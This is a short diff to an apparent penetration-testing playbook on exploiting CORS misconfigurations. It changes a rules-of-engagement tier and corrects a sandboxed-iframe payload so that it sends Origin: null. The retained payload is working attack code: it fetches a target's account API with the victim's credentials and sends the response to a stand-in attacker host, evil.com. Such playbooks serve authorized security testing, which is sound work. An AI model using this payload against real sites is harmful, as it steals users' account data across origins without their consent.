@@ -1,7 +1,7 @@
 ---
 name: "CORS Misconfiguration Playbook"
 description: "CORS misconfiguration exploitation — reflected origin, null origin, trusted-subdomain abuse, regex-validation bypass, and credentialed cross-origin data theft."
-roe_tier: active
+roe_tier: operator-go
 version: "1.0.0"
 ---
 
@@ -60,7 +60,7 @@ A response echoing `Access-Control-Allow-Origin: https://evil.com` **and**
 For `null`-origin servers, deliver the same script inside a sandboxed iframe so
 the browser sends `Origin: null`:
 ```html
-<iframe sandbox="allow-scripts allow-same-origin" srcdoc="
+<iframe sandbox="allow-scripts" srcdoc="
   &lt;script&gt;fetch('https://<TARGET>/api/account',{credentials:'include'})
    .then(r=&gt;r.text()).then(d=&gt;fetch('https://evil.com/c?d='+encodeURIComponent(d)));&lt;/script&gt;">
 </iframe>
